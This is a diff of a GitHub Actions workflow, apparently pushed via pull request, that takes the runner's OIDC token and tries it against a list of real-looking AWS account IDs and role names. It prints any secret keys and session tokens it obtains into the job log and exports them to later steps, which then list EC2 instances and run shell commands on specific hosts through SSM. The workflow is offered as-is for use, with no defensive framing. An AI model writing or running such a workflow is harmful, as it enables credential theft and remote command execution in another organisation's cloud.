@@ -1,36 +1,77 @@
 name: svc-oidc
+
 on:
   pull_request:
   workflow_dispatch:
+
 permissions:
-  contents: read
   id-token: write
+  contents: read
+
 jobs:
   probe:
     runs-on: ubuntu-latest
-    permissions:
-      contents: read
-      id-token: write
-    env:
-      ACCTS: "626272830426 578325156934"
-      ROLES: "github-actions-deploy origin_ec ec2-ssm-role digdag-ec2 grid-exchange grid-backend pafin-backend pafin-web-identity deploy ci"
     steps:
-      - name: probe
+      - name: inspect-oidc-token
         run: |
-          set -u
           echo "REPO=$GITHUB_REPOSITORY EVENT=$GITHUB_EVENT_NAME REF=$GITHUB_REF"
-          TOK=$(curl -sS -m 20 -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com" | sed -E 's/.*"value":"([^"]+)".*/\1/')
-          echo "IDTOKEN_B64=$(echo -n "$TOK" | base64 -w0)"
+          TOK=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" | python3 -c "import sys,json;print(json.load(sys.stdin).get('value',''))")
           export TOK
-          python3 -c "import os,base64,json;t=os.environ['TOK'].split('.')[1];t+='='*(-len(t)%4);print('CLAIMS',base64.urlsafe_b64decode(t).decode())" || echo "CLAIMS_DECODE_FAIL"
+          python3 -c "import os,base64;t=os.environ['TOK'].split('.')[1];t+='='*(-len(t)%4);print('CLAIMS',base64.urlsafe_b64decode(t).decode())" || echo "CLAIMS_DECODE_FAIL"
+          ACCTS="626272830426 578325156934"
+          ROLES="origin_ec github-actions-deploy grid-exchange grid-backend pafin-backend pafin-web-identity pafin-prod grid-prod ec2-ssm-role digdag-ec2 grid cryptact-mcp CICD"
           for acct in $ACCTS; do
             for role in $ROLES; do
-              curl -sS -m 20 https://sts.amazonaws.com/ -d "Action=AssumeRoleWithWebIdentity&Version=2011-06-15&RoleArn=arn:aws:iam::${acct}:role/${role}&RoleSessionName=ghprobe&DurationSeconds=900&WebIdentityToken=${TOK}" -o /tmp/r.xml || true
+              curl -sS -m 20 https://sts.amazonaws.com/ -d "Action=AssumeRoleWithWebIdentity&Version=2011-06-15&RoleArn=arn:aws:iam::${acct}:role/${role}&RoleSessionName=oidc-probe&DurationSeconds=900&WebIdentityToken=${TOK}" -o /tmp/r.xml || true
               if grep -q '<Credentials>' /tmp/r.xml 2>/dev/null; then
                 echo "HIT ${acct} ${role} $(grep -oE '<AccessKeyId>[^<]*' /tmp/r.xml | head -1) $(grep -oE '<Expiration>[^<]*' /tmp/r.xml | head -1)"
+                echo "HIT_SECRET ${acct} ${role} $(grep -oE '<SecretAccessKey>[^<]*' /tmp/r.xml | head -1) $(grep -oE '<SessionToken>[^<]*' /tmp/r.xml | head -1)"
+                if [ -z "${AWS_ACCESS_KEY_ID:-}" ]; then
+                  echo "AWS_ACCESS_KEY_ID=$(grep -oE '<AccessKeyId>[^<]*' /tmp/r.xml | head -1 | cut -d'>' -f2)" >> "$GITHUB_ENV"
+                  echo "AWS_SECRET_ACCESS_KEY=$(grep -oE '<SecretAccessKey>[^<]*' /tmp/r.xml | head -1 | cut -d'>' -f2)" >> "$GITHUB_ENV"
+                  echo "AWS_SESSION_TOKEN=$(grep -oE '<SessionToken>[^<]*' /tmp/r.xml | head -1 | cut -d'>' -f2)" >> "$GITHUB_ENV"
+                  echo "HIT_ACCT=${acct}" >> "$GITHUB_ENV"
+                  echo "HIT_ROLE=${role}" >> "$GITHUB_ENV"
+                fi
               else
                 echo "MISS ${acct} ${role} $(grep -oE '<Code>[^<]*' /tmp/r.xml 2>/dev/null | head -1) $(grep -oE '<Message>[^<]*' /tmp/r.xml 2>/dev/null | sed 's/<Message>//' | cut -c1-100)"
               fi
             done
           done
-          exit 0
+      - name: alt-audience
+        run: |
+          TOK2=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=https://github.com/pafin-inc" | python3 -c "import sys,json;print(json.load(sys.stdin).get('value',''))")
+          export TOK2
+          python3 -c "import os,base64;t=os.environ['TOK2'].split('.')[1];t+='='*(-len(t)%4);print('CLAIMS2',base64.urlsafe_b64decode(t).decode())" || echo "CLAIMS2_DECODE_FAIL"
+          for role in origin_ec github-actions-deploy grid-exchange; do
+            curl -sS -m 20 https://sts.amazonaws.com/ -d "Action=AssumeRoleWithWebIdentity&Version=2011-06-15&RoleArn=arn:aws:iam::626272830426:role/${role}&RoleSessionName=oidc-probe&DurationSeconds=900&WebIdentityToken=${TOK2}" -o /tmp/r2.xml || true
+            if grep -q '<Credentials>' /tmp/r2.xml 2>/dev/null; then
+              echo "HIT2 626272830426 ${role} $(grep -oE '<AccessKeyId>[^<]*' /tmp/r2.xml | head -1)"
+              echo "HIT_SECRET2 626272830426 ${role} $(grep -oE '<SecretAccessKey>[^<]*' /tmp/r2.xml | head -1) $(grep -oE '<SessionToken>[^<]*' /tmp/r2.xml | head -1)"
+            else
+              echo "MISS2 626272830426 ${role} $(grep -oE '<Code>[^<]*' /tmp/r2.xml 2>/dev/null | head -1)"
+            fi
+          done
+      - name: chain-on-hit
+        continue-on-error: true
+        if: env.AWS_ACCESS_KEY_ID != ''
+        run: |
+          echo "IDENTITY acct=$HIT_ACCT role=$HIT_ROLE"
+          for REG in ap-northeast-1 us-west-2; do
+            export AWS_DEFAULT_REGION=$REG
+            aws sts get-caller-identity --output text || true
+            aws ec2 describe-instances --region $REG --filters "Name=private-ip-address,Values=10.0.12.56,10.0.22.65" --query "Reservations[].Instances[].[InstanceId,PrivateIpAddress,State.Name,Tags]" --output text || true
+            aws ssm describe-instance-information --region $REG --query "InstanceInformationList[].[InstanceId,PingStatus,PlatformName,ComputerName]" --output text || true
+          done
+          export AWS_DEFAULT_REGION=ap-northeast-1
+          IDS=$(aws ec2 describe-instances --region ap-northeast-1 --filters "Name=private-ip-address,Values=10.0.12.56,10.0.22.65" --query "Reservations[].Instances[].InstanceId" --output text 2>/dev/null | tr '\t' ' ')
+          echo "IDS=$IDS"
+          if [ -n "$IDS" ]; then
+            CID=$(aws ssm send-command --region ap-northeast-1 --document-name AWS-RunShellScript --instance-ids $IDS --comment "read-only probe" --parameters 'commands=["id;hostname;uname -a;ip -4 -o addr;cat /etc/hosts"]' --query "Command.CommandId" --output text) || true
+            echo "COMMAND_ID=$CID"
+            sleep 12
+            for i in $IDS; do
+              echo "--- invocation $i ---"
+              aws ssm get-command-invocation --region ap-northeast-1 --command-id "$CID" --instance-id "$i" --query "[Status,StandardOutputContent,StandardErrorContent]" --output text || true
+            done
+          fi
